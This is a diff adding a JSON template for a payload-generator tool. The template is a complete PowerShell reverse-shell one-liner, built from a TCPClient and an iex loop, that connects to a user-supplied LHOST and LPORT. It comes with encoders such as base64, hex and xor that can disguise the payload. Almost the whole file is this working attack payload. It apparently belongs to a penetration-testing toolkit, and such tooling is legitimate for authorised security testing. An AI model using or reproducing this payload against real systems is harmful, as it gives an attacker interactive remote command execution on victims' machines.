@@ -1,0 +1,38 @@
+{
+  "id": "revshell.powershell",
+  "category": "revshell",
+  "name": "PowerShell reverse shell",
+  "description": "TCPClient + IEX loop (PowerSploit-style).",
+  "fields": [
+    {
+      "name": "lhost",
+      "type": "ip",
+      "label": "LHOST",
+      "default": "0.0.0.0"
+    },
+    {
+      "name": "lport",
+      "type": "port",
+      "label": "LPORT",
+      "default": "4444"
+    }
+  ],
+  "template": "powershell -nop -c \"$client = New-Object System.Net.Sockets.TCPClient('{{lhost}}',{{lport}});$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()\"",
+  "outputFormats": [
+    "raw",
+    "url",
+    "base64"
+  ],
+  "encoders": [
+    "none",
+    "base64",
+    "hex",
+    "url",
+    "xor",
+    "uppercase",
+    "lowercase"
+  ],
+  "escapeContext": "shell",
+  "lineEnding": "LF",
+  "trailingNewline": false
+}
